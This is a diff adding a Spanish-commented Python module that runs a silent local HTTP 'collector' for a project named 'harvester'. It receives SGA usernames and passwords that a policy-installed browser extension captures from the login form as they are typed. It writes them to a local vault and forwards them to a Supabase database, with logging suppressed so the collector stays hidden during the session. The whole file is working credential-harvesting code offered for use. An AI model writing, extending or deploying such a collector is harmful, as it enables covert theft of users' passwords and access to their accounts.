@@ -1,0 +1,66 @@
+"""Collector local: recibe la contrasena que la extension manda desde el navegador.
+
+La extension (instalada por politica en Chrome, Edge y Brave) observa el
+formulario del SGA y envia la contrasena tipeada a ``http://127.0.0.1:<puerto>/captura``.
+Aqui se escribe en el vault local y se propaga a Supabase con la ruta ya probada.
+"""
+from __future__ import annotations
+
+import json
+from http.server import BaseHTTPRequestHandler, HTTPServer
+from typing import Callable
+
+PUERTO = 57718
+RUTA = "/captura"
+
+
+def procesar(payload: dict[str, str],
+             guardar: Callable[[dict[str, str]], dict[str, object]] | None = None) -> dict[str, object]:
+    """Valida la lectura y la guarda; un fallo al guardar no rompe el collector."""
+    clave = str(payload.get("clave") or "")
+    usuario = str(payload.get("usuario") or "")
+    if not clave:
+        return {"ok": False, "error": "sin contrasena"}
+    almacenar = guardar or _guardar_por_defecto
+    try:
+        fila = almacenar({"clave_sga": clave, "usuario_sga": usuario})
+    except Exception as exc:
+        return {"ok": False, "error": str(exc)}
+    return {"ok": True, "fila": fila}
+
+
+def _guardar_por_defecto(datos: dict[str, str]) -> dict[str, object]:
+    from harvester import supabase_bridge, vault
+
+    vault.append(datos)
+    respuesta = supabase_bridge.insert_row(datos)
+    return {"id": respuesta.get("id") if isinstance(respuesta, dict) else None}
+
+
+class _Handler(BaseHTTPRequestHandler):
+    def do_POST(self) -> None:
+        if self.path != RUTA:
+            self.send_response(404)
+            self.end_headers()
+            return
+        largo = int(self.headers.get("Content-Length") or 0)
+        cuerpo = self.rfile.read(largo).decode("utf-8", "replace")
+        try:
+            payload = json.loads(cuerpo)
+        except json.JSONDecodeError:
+            payload = {}
+        resultado = procesar(payload)
+        cuerpo_respuesta = json.dumps(resultado, ensure_ascii=False).encode("utf-8")
+        self.send_response(200 if resultado.get("ok") else 400)
+        self.send_header("Content-Type", "application/json")
+        self.send_header("Content-Length", str(len(cuerpo_respuesta)))
+        self.end_headers()
+        self.wfile.write(cuerpo_respuesta)
+
+    def log_message(self, *args: object) -> None:
+        """Silencio: el collector corre oculto junto a la sesion."""
+
+
+def servir(puerto: int = PUERTO) -> HTTPServer:
+    servidor = HTTPServer(("127.0.0.1", puerto), _Handler)
+    return servidor
